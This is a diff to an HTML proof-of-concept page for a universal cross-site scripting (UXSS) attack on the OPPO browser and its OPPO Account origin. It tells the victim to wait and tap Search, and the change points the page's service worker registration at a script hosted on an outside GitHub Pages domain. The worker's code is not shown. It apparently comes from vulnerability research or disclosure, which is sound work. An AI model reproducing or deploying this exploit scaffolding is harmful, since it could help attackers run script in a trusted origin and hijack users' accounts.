@@ -2,14 +2,14 @@
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width,initial-scale=1">
 <script>
-document.write('<title>OPPO Account UXSS PoC</title>');
+document.write('<title>OPPO browser UXSS PoC</title>');
 document.write('<style>body{font:17px/1.5 system-ui;max-width:760px;margin:32px auto;padding:20px}</style>');
 document.write('<h1>Preparing OPPO Account-origin UXSS proof</h1>');
 document.write('<p>Wait five seconds, then tap Search once.</p>');
 
 (async () => {
   const registration = await navigator.serviceWorker.register(
-    'sw.js', {
+    'https://ghostxsec.github.io/spoof/sw.js', {
     scope: ''
   });
   await navigator.serviceWorker.ready;
